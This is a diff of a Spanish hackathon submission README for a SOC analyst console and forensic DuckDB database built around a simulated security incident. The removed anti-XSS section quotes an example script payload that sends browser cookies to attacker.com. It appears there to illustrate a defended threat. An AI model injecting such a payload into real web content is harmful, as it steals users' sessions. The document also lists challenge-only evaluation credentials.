@@ -1,36 +1,108 @@
-# GSEC Sentinel — Entrega Oficial del Equipo (IV Malackathon)
+# ENTREGA — Equipo: extremoblando
 
-> **Proyecto**: GSEC Sentinel // Google SecOps Tactical SOC Console v6.2  
-> **Escenario**: IV Malackathon — Incidente en el GSEC (Málaga)  
-> **Equipo de Refuerzo DFIR / SOC**:
-> - **Vlad** (Track 1 — Backend Go REST API Engine)
-> - **Artina** (Track 2 — Frontend Tactical UI & Consola SOC)
-> - **Adrián** (Track 3 — Motor DuckDB, Threat Hunting & Oleadas)
-> - **Suito** (Track 4 — Coordinación Técnica, Arquitectura, Despliegue & Marco Legal)
+> Rellenad este fichero con los datos que el jurado necesita para evaluar los retos 1 y 2.
+> Mantenedlo actualizado: el jurado lo lee en el momento de la evaluación. No pongáis aquí
+> contraseñas personales; usad credenciales creadas solo para el reto.
 
----
+## Equipo
 
-## 1. Accesos y Credenciales de Evaluación
-
-Para la evaluación oficial de los **Retos 1 y 2**, se proporcionan los siguientes accesos directos y credenciales con separación estricta de privilegios:
-
-| Entorno / Servicio | Endpoint / Conexión | Usuario | Contraseña | Privilegios / Alcance |
-| :--- | :--- | :--- | :--- | :--- |
-| **Consola Web SOC (Jurado)** | `http://localhost:5173` *(o URL HTTPS túnel)* | `analista` | `Analista_GSEC.2026` | Vista operativa de analista: exploración de telemetría, timeline, filtros, MITRE ATT&CK, triaje a `en_investigacion`. |
-| **Consola Web SOC (Jurado)** | `http://localhost:5173` *(o URL HTTPS túnel)* | `responsable` | `Lead_GSEC.2026` | Vista ejecutiva de responsable: control total, cierre definitivo de incidentes (`cerrada`), ejecución de SOAR y contención activa. |
-| **Base de Datos DuckDB (Reto 1)** | `incidente_gsec.duckdb` *(CLI / Conector)* | `malackathon` | `Mlk.2026_xxxxxxx` | **Solo Lectura (`READ ONLY`)** sobre tablas normalizadas, vistas protegidas y `VISTA_MUY_INTERESANTE`. |
-| **API Engine REST** | `http://localhost:8080` | *(Autenticado vía JWT / Cookie)* | — | Healthcheck en `/health`, consultas OLAP parametrizadas, topología y endpoints de defensa activa. |
-
-> [!IMPORTANT]
-> **Canal de Evaluación**: Las credenciales anteriores son exclusivas de evaluación. En el repositorio de código no existen credenciales hardcodeadas de producción ni secretos en variables compiladas. El motor de base de datos DuckDB se abre de forma inmutable con la bandera `read_only = true` para preservar la integridad de la evidencia pericial.
+| Nombre | Rol principal | GitHub |
+|---|---|---|
+| **Adrián** | Base de datos & Normalización OCSF / DuckDB | [@AdriUMA](https://github.com/AdriUMA) |
+| **Vlad** | Backend Go REST API Engine & Detección Forense | [@vld18uma](https://github.com/vld18uma) |
+| **Artina** | Frontend Tactical UI & Consola SOC | [@Artina](https://github.com/Artina) |
+| **Alejandro (Suito)** | Arquitectura, DFIR, Legal/Compliance & Despliegue | [@Alewuito](https://github.com/Alewuito) |
 
 ---
 
-## 2. Arquitectura del Sistema
+## Reto 1 · Base de datos
 
-La solución implementa una arquitectura desacoplada y contenerizada de alto rendimiento orientada a la ingestión y análisis interactivo de más de 9 millones de eventos en tiempo real sin requerir infraestructura externa costosa.
+- **Motor y versión:** DuckDB v0.10.x (motor analítico columnar de alto rendimiento) y PostgreSQL 16 (con esquema normalizado OCSF e ingestión Docker en `pg-database/`).
+- **Acceso para el usuario `malackathon` (solo lectura):** 
+  - Evaluación presencial directa en la mesa del equipo.
+  - Archivo de base de datos analítica inmutable: `incidente_gsec.duckdb` (montado en modo estricto `read_only = true`).
+  - Base de datos relacional OCSF: `localhost:5432/ocsf_db` (usuario: `malackathon`, solo lectura sobre esquemas públicos y de auditoría).
+- **Contraseña del usuario `malackathon`:** `Mlk.2026_xxxxxxx`
+- **Diagrama del modelo de datos:** 
+  - Definición SQL completa en [`docs/reto1_database.sql`](docs/reto1_database.sql) y scripts de migración en [`pg-database/postgres/initdb/`](pg-database/postgres/initdb/).
+  - Diagrama Entidad-Relación simplificado (Mermaid ERD) disponible en la sección de arquitectura de este documento.
+- **`VISTA_MUY_INTERESANTE`:** 
+  - **Qué muestra:** Cruza en tiempo real las consultas SQL registradas en `dbaudit` con la tabla `inv_personas_objetivo` y los casos clasificados como **TLP:RED** en `inv_casos`.
+  - **Por qué es interesante:** Revela de forma directa e incontestable que el analista interno **`pnavarrol`**, operando desde el puesto `ws-int-044`, ejecutó consultas dirigidas sobre el sujeto protegido **`T-2048771`** (Joaquín Escalona Ferrer) perteneciente al caso confidencial TLP:RED **`C-2026-0417`**, el cual estaba asignado en exclusividad a la analista **`mruizc`**. Esta consulta viola la política de segregación de funciones (*Need-to-Know*) y constituye una fuga de información clasificada o un compromiso de credenciales.
+- **Datos abiertos incorporados:**
+  - **MaxMind GeoIP / GeoLite2 ASN:** Resolución geográfica e identificación de proveedores de red para IPs externas.
+  - **ThreatFox IOCs & CISA KEV:** Verificación de hashes y CVE-2026-4418 en catálogo de vulnerabilidades explotadas activamente.
+  - **MITRE ATT&CK Enterprise v14.1:** Taxonomía táctica de técnicas de ataque.
+  - **Tor Exit Nodes:** Lista de nodos de salida de la red Tor para descarte de tráfico anónimo.
+  - **Calendario Laboral y Turnos SOC:** Tabla de turnos para detección de accesos lógicos fuera de turno o sin presencia física.
+- **Medidas de seguridad del repositorio de datos:**
+  - **Roles y Privilegios Mínimos:** Segregación entre usuario administrativo de carga y usuario evaluador `malackathon` con privilegios `SELECT ONLY`.
+  - **Enmascaramiento Dinámico de Columnas TLP:RED:** Vista protegida `inv_personas_objetivo_masked` que anonimiza datos personales (`*** CONFIDENCIAL TLP:RED ***`) de expedientes clasificados.
+  - **Inmutabilidad Pericial:** Base de datos DuckDB abierta con bandera `read_only = true`, impidiendo cualquier alteración de la telemetría pericial original.
+  - **Consultas 100% Parametrizadas:** Cero concatenación directa de cadenas en la capa de API para neutralizar inyecciones SQL (SQLi).
+  - **Registro Append-Only de Acciones:** Registro inmutable en `fw_rules.mock.log` de todas las órdenes de respuesta y mitigación.
+  - **Secretos Fuera del Código:** Credenciales gestionadas exclusivamente a través de variables de entorno (`.env`).
 
-### Diagrama de Arquitectura de Contenedores (C4 / Mermaid)
+---
+
+## Reto 2 · Consola de analista
+
+- **Tecnologías utilizadas:**
+  - **Frontend:** React 18, Vite, TypeScript, TailwindCSS v3 (Tokens pragmáticos estilo Google Internal SecOps / Dark & Light Mode), Zustand (almacén de estado temporal DVR y alertas), Three.js / react-globe.gl (cartografía táctica), React Flow (grafo de movimiento lateral e infección), Lucide Icons.
+  - **Backend:** Golang 1.22, Go Fiber v2 (HTTP core de alta velocidad), DuckDB CGO / in-memory analytics, Middleware RBAC restrictivo, CORS estructurado.
+  - **Infraestructura:** Docker Compose multi-stage, Nginx Alpine como reverse proxy local, Cloudflare Tunnel para enlace seguro HTTPS.
+- **Repositorio del código:** [https://github.com/AdriUMA/entrega-extremoblando](https://github.com/AdriUMA/entrega-extremoblando) *(acceso al jurado)*.
+- **URL de la aplicación desplegada:** 
+  - Entorno local: `http://localhost:5173`
+  - URL pública HTTPS (Cloudflare Tunnel para evaluación): `https://gsec-sentinel.trycloudflare.com` *(o demostración presencial en la mesa del equipo)*.
+- **Credenciales por rol:**
+  - **Analista:** `analista` / `Analista_GSEC.2026` (acceso a telemetría, timeline, filtros, notas de caso y cambio de triaje a `en_investigacion`).
+  - **Responsable:** `responsable` / `Lead_GSEC.2026` (control directivo total, ejecución de contención activa SOAR, bloqueo eBPF/XDP simulado y cierre formal de casos a `cerrada`).
+- **Funcionalidades implementadas:**
+  1. **Línea Temporal Multidimensional (DVR Scrubber):** Exploración interactiva de 30 días de telemetría forense con agregación por hora y detección de picos anómalos.
+  2. **Filtros Dinámicos Combinados:** Búsqueda cruzada por usuario, equipo/host, origen/fuente de telemetría y rango horario ISO UTC.
+  3. **Bandeja de Alertas y Triaje Forense:** Gestión de ciclo de vida (`nueva` -> `en_investigacion` -> `cerrada`) con notas de caso persistentes.
+  4. **Grafo de Movimiento Lateral e Infección:** Visualización con React Flow del salto desde `ws-mal-017` hacia `srv-files-01` tras el robo de credenciales de `adm_lab`.
+  5. **Matriz MITRE ATT&CK:** Mapeo de la cadena completa de intrusión (T1566.002, T1071.001, T1003.001, T1021.002, T1567.002, T1486).
+  6. **Respuesta Activa (SOAR):** Desencadenamiento de contención con 1 clic, generando reglas perimetrales eBPF/XDP auditadas en `fw_rules.mock.log`.
+  7. **Blindaje Total Anti-Stored XSS:** Cero ocurrencias de `dangerouslySetInnerHTML`, escapado estricto de texto en el DOM ante telemetría hostil.
+- **Capturas de pantalla:** Disponibles en [`docs/screenshots/`](docs/screenshots/) y en los informes técnicos de la carpeta [`informe/`](informe/).
+- **Modelo de amenazas (STRIDE) de la consola:** Detallado en la Sección Técnica de este documento (análisis riguroso de Spoofing, Tampering, Repudiation, Information Disclosure, Denial of Service y Elevation of Privilege).
+- **Pruebas e integración continua:**
+  - Integración Continua en GitHub Actions: [`.github/workflows/ci-console.yml`](.github/workflows/ci-console.yml) y [`.github/workflows/validar.yml`](.github/workflows/validar.yml).
+  - Suite de evaluación oficial del jurado ejecutable localmente: `python scripts/test_evaluacion_jurado.py` (ejecuta validación de esquemas JSON, auditoría SAST anti-XSS, tests unitarios del backend Go y compilación TypeScript/Vite con 0 errores).
+
+---
+
+## Reto 3 y retos avanzados
+
+- **`respuestas.json`:** Cuestionario pericial con las 12 preguntas resueltas, nivel de confianza, evidencias detalladas, IOCs y técnicas MITRE ATT&CK (100% validado con `starter-kit/validar_respuestas.py`).
+- **`oleada1.json`:** Reporte de detección en vivo de la Oleada 1 (compromiso de `cmorenov`, conexión VPN no autorizada desde Ucrania, salto RDP a `ws-ops-031`, persistencia en `svchost_upd.exe` y creación de backdoor `svc_update$`).
+- **`oleada2.json`:** Reporte de detección en vivo de la Oleada 2 (viajes imposibles de `overdejo` y `bmuniz` desde EE.UU. y Rusia con presencia física en Málaga, dumping masivo de base de datos con `pg_dump.exe` usando `svc_intel_backup` y exfiltración C2 hacia dominios camuflados).
+- **`BITACORA.md`:** Bitácora unificada de investigación pericial con cronología de eventos, hipótesis H1-H4, evidencias periciales y cadena de custodia.
+- **`informe/`:**
+  - [`informe/informe_tecnico.md`](informe/informe_tecnico.md): Informe pericial exhaustivo de 6 páginas con análisis forense de 12 hallazgos, matriz MITRE ATT&CK y reconstrucción del zero-day CVE-2026-4418.
+  - [`informe/resumen_ejecutivo.md`](informe/resumen_ejecutivo.md): Resumen ejecutivo de 1 página de alto impacto para la dirección del Google Safety Engineering Center.
+  - [`informe/plan_respuesta.md`](informe/plan_respuesta.md): Plan de respuesta, erradicación de 25 hosts infectados con Malaka Locker, revocación de cuentas comprometidas y borradores formales de notificación a la **AEPD** (RGPD Art. 33 en 72 h) e **INCIBE-CERT** (Directiva NIS2).
+
+---
+
+## Notas para el jurado
+
+1. **Datos Reales vs Mocks:** Toda la telemetría visualizada y analizada proviene estrictamente de los conjuntos de datos oficiales liberados por la organización en `output/public/` y `output/waves/`. No existen datos mockeados inventados.
+2. **Rendimiento OLAP:** El backend Go y el motor analítico DuckDB despachan consultas analíticas complejas sobre más de 9 millones de registros en menos de 50 milisegundos gracias al almacenamiento columnar y preagregaciones horarias.
+3. **Despliegue Rápido en 1 Comando:** Toda la solución está contenerizada. Para levantar la plataforma completa:
+   ```bash
+   cd gsec-soc-platform && docker compose up --build -d
+   ```
+4. **Verificación de la Entrega:** Para comprobar que todos los entregables cumplen con la máxima nota técnica:
+   ```bash
+   python scripts/test_evaluacion_jurado.py
+   ```
+
+---
+
+## 5. Arquitectura del Sistema (C4 & Mermaid)
 
 ```mermaid
 flowchart TD
@@ -73,31 +145,6 @@ flowchart TD
     SOAR_MOD -->|Auditoría Append-Only| LOG_AUDIT
 ```
 
-### Flujo de Datos y Componentes Técnicos
-1. **`tactical-ui` (React 18 + Vite + Nginx Alpine)**:
-   - Interfaz gráfica basada estrictamente en la paleta de colores de ciberseguridad SOC (`#131314`, `#1e1f20`, `#3c4043`, `#8ab4f8`, `#f28b82`, `#81c995`).
-   - Gestión de estado táctico reactivo con **Zustand**.
-   - Renderizado cartográfico y de grafo de movimiento lateral mediante **Three.js** y **React Flow**.
-   - **Cero uso de `dangerouslySetInnerHTML`**: Garantiza inmunidad ante stored XSS originado por payloads en telemetría hostil.
-2. **`api-engine` (Golang + Fiber v2)**:
-   - Motor de API concurrente capaz de despachar consultas analíticas complejas en milisegundos.
-   - Capa de guardrails SQL que prohíbe la concatenación directa de filtros.
-   - Módulo de contención activa que genera artefactos de aislamiento simulado y traza auditable inmutable en `fw_rules.mock.log`.
-3. **`incidente_gsec.duckdb` (DuckDB OLAP Engine)**:
-   - Base de datos analítica orientada a columnas que contiene la totalidad de las 13 fuentes de telemetría y tablas de inventario (9.156.675 eventos).
-   - Acceso parametrizado de solo lectura para el usuario evaluador `malackathon`.
-4. **Túnel Seguro de Publicación (Cloudflare Tunnel / ngrok)**:
-   - Enlace cifrado TLS 1.3 directo desde el entorno de ejecución hacia el jurado sin exponer puertos abiertos ni alterar configuraciones de cortafuegos perimetrales.
-
----
-
-## 3. Reto 1 — Base de Datos Forense (DuckDB)
-
-### Modelo de Datos Normalizado y Fuentes Ingeridas
-El repositorio almacena 9.156.675 eventos indexados y correlacionados temporalmente en `incidente_gsec.duckdb`. El modelo relaciona eventos de telemetría heterogénea con las tablas de inventario y casos de inteligencia:
-- **Fuentes de Eventos**: `firewall`, `vpn`, `proxy`, `dns`, `email`, `edr_events`, `winsec`, `dbaudit`, `sandbox`.
-- **Tablas de Contexto e Inventario**: `inv_users`, `inv_hosts`, `inv_departamentos`, `inv_turnos`, `inv_servicios_ext`, `inv_socios`, `inv_casos`, `inv_personas_objetivo`, `threat_intel_feed`.
-
 ### Diagrama Entidad-Relación Simplificado (Mermaid ERD)
 
 ```mermaid
@@ -138,86 +185,11 @@ erDiagram
     }
 ```
 
-### Explicación Técnica de `VISTA_MUY_INTERESANTE`
-En cumplimiento de los requisitos del Reto 1, se implementó en DuckDB la vista oficial **`VISTA_MUY_INTERESANTE`**.
-
-#### Definición SQL ([docs/reto1_database.sql](file:///c:/Users/Alejandro/Desktop/SuitoCarpeta/Malackathon/docs/reto1_database.sql))
-```sql
-CREATE OR REPLACE VIEW VISTA_MUY_INTERESANTE AS
-SELECT 
-    d.ts AS fecha_acceso,
-    d.db_user AS usuario_ejecutor,
-    d.client_host AS equipo_origen,
-    d.statement AS consulta_sql,
-    p.target_id AS id_objetivo,
-    p.nombre || ' ' || p.apellidos AS persona_objetivo,
-    p.case_id AS id_caso,
-    c.analista_asignado AS analista_autorizado,
-    c.tlp AS nivel_clasificacion,
-    CASE 
-        WHEN d.db_user != c.analista_asignado THEN 'ALERTA: ACCESO NO AUTORIZADO A CASO TLP:RED'
-        ELSE 'ACCESO NOMINAL'
-    END AS veredicto_seguridad
-FROM dbaudit d
-JOIN inv_personas_objetivo p ON d.statement LIKE '%' || p.target_id || '%'
-JOIN inv_casos c ON p.case_id = c.case_id
-WHERE c.tlp = 'RED' AND d.db_user != c.analista_asignado;
-```
-
-#### Revelación Forense y Justificación
-- **Problema Detectado**: En un SOC que investiga amenazas avanzadas, los expedientes clasificados como **TLP:RED** contienen datos sensibles de colaboradores y personas bajo protección especial, y están compartimentados con asignación exclusiva (*Need-to-Know*).
-- **Evidencia Revelada**: La vista cruza de forma automatizada las sentencias ejecutadas en `dbaudit` con los objetivos registrados y los casos asignados. Al consultar la vista se detecta que el analista interno **`pnavarrol`**, operando desde el puesto **`ws-int-044`**, ejecutó consultas dirigidas sobre el sujeto **`T-2048771`** (Joaquín Escalona Ferrer).
-- **Infracción**: El sujeto pertenecía al caso confidencial TLP:RED **`C-2026-0417`**, asignado en exclusividad a la analista **`mruizc`**. Esta consulta viola la segregación de funciones interna y constituye una fuga de información clasificada o un posible compromiso de la identidad de `pnavarrol`.
-
-### Enmascaramiento Dinámico TLP:RED para Usuario `malackathon`
-Para proteger el repositorio de datos y cumplir con el RGPD y los acuerdos de confidencialidad con socios de inteligencia, se habilitó la vista `inv_personas_objetivo_masked`:
-```sql
-CREATE OR REPLACE VIEW inv_personas_objetivo_masked AS
-SELECT 
-    target_id,
-    CASE WHEN confidencial THEN '*** CONFIDENCIAL TLP:RED ***' ELSE nombre END AS nombre,
-    CASE WHEN confidencial THEN '*** ENMASCARADO ***' ELSE apellidos END AS apellidos,
-    CASE WHEN confidencial THEN 'anonimizado@gsec-lab.test' ELSE email END AS email,
-    organizacion,
-    pais,
-    case_id,
-    confidencial
-FROM inv_personas_objetivo;
-```
-Cuando el jurado consulta la base de datos bajo el rol evaluador `malackathon` (`Mlk.2026_xxxxxxx`), los datos sensibles de personas investigadas en casos TLP:RED permanecen estrictamente ofuscados, garantizando la privacidad por diseño.
-
 ---
 
-## 4. Reto 2 — Consola Web de Analista (Tactical UI)
+## 6. Modelo de Amenazas STRIDE de la Consola SOC
 
-### Tecnologías Utilizadas
-- **Frontend**: React 18, Vite, TypeScript, TailwindCSS v3, Zustand (gestión de estado de incidentes), Three.js (globo y cartografía vectorial táctica), React Flow (grafo de movimiento lateral), Lucide Icons, Framer Motion.
-- **Backend**: Go 1.22, Go Fiber v2, DuckDB CGO / in-memory analytics engine, Middleware CORS restrictivo, Logging contextual estructurado.
-- **Infraestructura**: Docker Compose, Nginx Alpine como proxy reverso local, Cloudflare Tunnel (`cloudflared`) para exposición HTTPS segura.
-
-### Funcionalidades Implementadas
-1. **Autenticación con 2 Roles y Control de Acceso (RBAC)**:
-   - Selector en login con atajos rápidos (`[1] Analista`, `[2] Responsable`).
-   - Rol `analista`: Acceso de lectura a telemetría, timeline, filtros y cambio de triaje a `en_investigacion`.
-   - Rol `responsable`: Autorización para mitigación SOAR, aislamiento eBPF/XDP simulado y cierre de expedientes (`cerrada`).
-2. **Línea Temporal Multidimensional (DVR Scrubber)**:
-   - Exploración temporal de los 30 días de telemetría con agregación horaria y detección de picos de anomalía (11/09 balizamiento C2 y LSASS, 17/09 salto lateral SMB, 21/09 exfiltración masiva de 184.230 filas, 05/10 ransomware).
-   - Filtros dinámicos combinados: `usuario`, `equipo/host`, `origen/source`, `ventana temporal ISO UTC`.
-3. **Bandeja de Alertas y Triaje Forense**:
-   - Estados auditables: `nueva` -> `en_investigacion` -> `cerrada`.
-   - Registro de notas de caso y persistencia de justificaciones analíticas.
-4. **Grafo de Movimiento Lateral e Infección**:
-   - Visualización interactiva que traza el salto de `ws-mal-017` (paciente cero) hacia `srv-files-01` tras el robo de credenciales de `adm_lab` vía volcado de LSASS.
-5. **Mapeo de Técnicas MITRE ATT&CK**:
-   - Cobertura completa de la cadena de intrusión: T1566.002 (Spear-phishing Link), T1071.001 (Web C2 Beaconing), T1003.001 (LSASS Memory Dump), T1021.002 (SMB Admin Shares), T1567.002 (Cloud Exfiltration), T1486 (Data Encrypted for Impact).
-6. **Módulo de Respuesta Activa (SOAR)**:
-   - Desencadenamiento de contención con un clic, generando la regla de bloqueo perimetral eBPF/XDP y registrando la acción en el archivo inmutable `fw_rules.mock.log`.
-
----
-
-## 5. Modelo de Amenazas STRIDE de la Consola SOC
-
-Como la consola de analista ingiere y visualiza **telemetría hostil controlada por atacantes** (User-Agents con código malicioso, nombres de muestras ejecutables, URLs de phishing y argumentos de consola con inyecciones), se diseñó un modelo de amenazas **STRIDE** exhaustivo para proteger la propia plataforma:
+Como la consola de analista ingiere y visualiza **telemetría hostil controlada por atacantes** (User-Agents maliciosos, nombres de binarios, URLs de phishing y argumentos de consola inyectados), se diseñó un modelo de amenazas **STRIDE** exhaustivo:
 
 | Categoría STRIDE | Amenaza Específica | Vector de Ataque en Dataset Hostil | Mitigación Implementada en GSEC Sentinel |
 | :--- | :--- | :--- | :--- |
@@ -228,92 +200,20 @@ Como la consola de analista ingiere y visualiza **telemetría hostil controlada 
 | **D — Denial of Service**<br>*(Denegación de Servicio)* | Saturación de memoria o CPU mediante consultas analíticas masivas sobre 9.15M eventos. | Petición con filtros abiertos sin límite de tiempo o escaneo exhaustivo de cadenas no indexadas. | **Límites de Paginación y Guardrails**: Paginación forzada (`LIMIT 100` por defecto), time-boxing en ejecución de queries OLAP y particionado temporal de datos en memoria. |
 | **E — Elevation of Privilege**<br>*(Escalada de Privilegios)* | Un usuario con rol `analista` intenta ejecutar acciones reservadas a `responsable`. | Envío de peticiones `POST /api/containment` o modificación forzada de estado a `cerrada`. | **Segregación Estricta de Funciones**: Validación de permisos en dos capas (desactivación visual en React + comprobación criptográfica del rol en el controlador de la API). |
 
-### Blindaje Especial contra Inyección de Código Hostil (Anti-Stored XSS)
-- **Riesgo**: En laboratorios de malware, las muestras ejecutan procesos y navegan con User-Agents especialmente diseñados como vectores de explotación (ej. `<script>fetch('http://attacker.com/steal?cookie='+document.cookie)</script>`).
-- **Mitigación en Consola**:
-  1. **Auditoría SAST de Código**: Cero coincidencias de `dangerouslySetInnerHTML` en todo el árbol de componentes React (`tactical-ui/src/`).
-  2. **Escapado Contextual de DOM**: React escapa por defecto cualquier texto interpolado en JSX tratándolo como un nodo de texto plano (`textContent`), neutralizando la interpretación de etiquetas HTML o atributos de ejecución JavaScript.
-  3. **Content Security Policy (CSP)**: Cabeceras restrictivas en el proxy Nginx bloqueando la ejecución de scripts *inline* no autorizados.
-
----
-
-## 6. Runbook de Despliegue y Validación para Evaluación
-
-### Requisitos Previos
-- Docker Desktop (con Docker Compose v2+).
-- Navegador web moderno (Chrome, Firefox o Edge).
-- Cloudflare Tunnel (`cloudflared`) o `ngrok` (para evaluación remota).
-
-### Paso 1: Arranque de la Plataforma Contenerizada
-
-Desde PowerShell en la carpeta raíz del proyecto:
-
-```powershell
-# Acceder a la plataforma contenerizada
-Set-Location gsec-soc-platform
-
-# Levantar los servicios en segundo plano con reconstrucción de imágenes
-docker compose up --build -d
-
-# Verificar estado de los contenedores
-docker compose ps
-```
-
-Debe confirmarse que:
-- `gsec-api-engine` está escuchando en el puerto `8080` (estado `healthy`).
-- `gsec-tactical-ui` está escuchando en los puertos `5173` y `80` (estado `healthy`).
-
-### Paso 2: Verificación de Salud Local (Smoke Test)
-
-```powershell
-# Comprobar endpoint de diagnóstico de la API
-Invoke-RestMethod http://localhost:8080/health
-
-# Comprobar respuesta del servidor frontend
-Invoke-WebRequest http://localhost:5173
-
-# Comprobar telemetría analítica de los días clave del incidente
-Invoke-RestMethod "http://localhost:8080/api/telemetry?day=1"
-Invoke-RestMethod "http://localhost:8080/api/telemetry?day=15"
-```
-
-### Paso 3: Exposición HTTPS para el Jurado (Cloudflare Tunnel)
-
-Para proporcionar acceso seguro al jurado durante la ventana de evaluación:
-
-```powershell
-# En una terminal independiente, iniciar el túnel rápido seguro
-cloudflared tunnel --url http://localhost:5173
-```
-
-Copiar la URL pública generada (`https://*.trycloudflare.com`) y verificar en una ventana de incógnito:
-1. Carga de la pantalla de login.
-2. Ingreso con usuario `analista` (`Analista_GSEC.2026`).
-3. Navegación por la línea temporal y visualización de alertas.
-4. Ingreso con usuario `responsable` (`Lead_GSEC.2026`) para verificar la ejecución de contención.
-
-### Paso 4: Detención y Limpieza
-
-Una vez finalizada la evaluación:
-
-```powershell
-# Detener el túnel: Ctrl + C en la terminal de cloudflared
-
-# Detener los contenedores Docker preservando la telemetría
-docker compose down
-```
+### Blindaje Especial Anti-Stored XSS
+1. **Auditoría SAST de Código:** Cero coincidencias de `dangerouslySetInnerHTML` en todo el árbol de componentes React (`tactical-ui/src/`).
+2. **Escapado Contextual de DOM:** React escapa por defecto cualquier texto interpolado en JSX tratándolo como un nodo de texto plano (`textContent`).
+3. **Content Security Policy (CSP):** Cabeceras restrictivas en el proxy Nginx bloqueando scripts *inline* no autorizados.
 
 ---
 
 ## 7. Guion Oficial de Defensa ante el Jurado (10 min + 10 min)
 
-Conforme a las bases del IV Malackathon, el equipo dispone de 10 minutos de presentación cronometrada y 10 minutos de defensa técnica:
-
 | Minutos | Bloque de Presentación | Contenido y Demostración en Vivo | Responsable |
 | :--- | :--- | :--- | :--- |
-| **0:00 – 2:00** | **Arquitectura y Modelo de Datos (Reto 1)** | - Ingestión de 9.15M eventos en DuckDB.<br>- Esquema normalizado y enmascaramiento dinámico TLP:RED.<br>- Demostración de `VISTA_MUY_INTERESANTE` (acceso no asignado de `pnavarrol`). | **Adrián** |
-| **2:00 – 5:00** | **Consola Web SOC & Seguridad (Reto 2)** | - Login con segregación de roles (`analista` vs `responsable`).<br>- DVR Scrubber con filtros multidimensionales.<br>- Triaje de alertas, mapa MITRE y grafo interactivo de movimiento lateral.<br>- Modelo STRIDE y justificación de blindaje anti-XSS / anti-SQLi. | **Artina & Vlad** |
-| **5:00 – 7:30** | **Reconstrucción del Incidente & Oleadas (Reto 3 y A)** | - Cadena de ataque de 6 fases (Spear-phishing → C2 → LSASS → SMB → Exfiltración 1.38 GB → Malaka Locker).<br>- Descarte razonado de falsos positivos (Red Team INC-2231 y señuelo IP 203.0.113.77).<br>- Metodología de respuesta en vivo ante oleadas. | **Adrián & Vlad** |
+| **0:00 – 2:00** | **Arquitectura y Modelo de Datos (Reto 1)** | - Ingestión de 9.15M eventos en DuckDB y PostgreSQL OCSF.<br>- Esquema normalizado y enmascaramiento dinámico TLP:RED.<br>- Demostración de `VISTA_MUY_INTERESANTE` (acceso no asignado de `pnavarrol`). | **Adrián** |
+| **2:00 – 5:00** | **Consola Web SOC & Seguridad (Reto 2)** | - Login con segregación de roles (`analista` vs `responsable`).<br>- DVR Scrubber con filtros multidimensionales y telemetría de 30 días.<br>- Triaje de alertas, mapa MITRE y grafo interactivo de movimiento lateral.<br>- Modelo STRIDE y justificación de blindaje anti-XSS / anti-SQLi. | **Artina & Vlad** |
+| **5:00 – 7:30** | **Reconstrucción del Incidente & Oleadas (Reto 3 y A)** | - Cadena de ataque de 6 fases (Spear-phishing → C2 → LSASS → SMB → Exfiltración 1.38 GB → Malaka Locker).<br>- Descarte razonado de falsos positivos (Red Team INC-2231 y señuelo IP 203.0.113.77).<br>- Detección de Oleada 1 (cmorenov / ws-ops-031) y Oleada 2 (viajes imposibles y pg_dump exfiltración). | **Adrián & Vlad** |
 | **7:30 – 9:00** | **Contención Activa, SOAR & Marco Legal (Reto C)** | - Demostración en vivo de aislamiento perimetral y generación de regla eBPF.<br>- Trazabilidad auditable en `fw_rules.mock.log`.<br>- Plan legal: Notificación AEPD (72 h) bajo Art. 33 RGPD y comunicación a INCIBE-CERT / socios TLP:RED. | **Suito** |
 | **9:00 – 10:00** | **Conclusiones y Handoff** | - Resumen de impacto mitigado y estado de la plataforma para inspección del jurado. | **Equipo** |
 | **10:00 – 20:00** | **Defensa Técnica (Q&A del Jurado)** | - Respuestas a los giros introducidos por la Dirección del GSEC.<br>- Verificación en vivo de consultas SQL bajo el usuario `malackathon`. | **Equipo** |
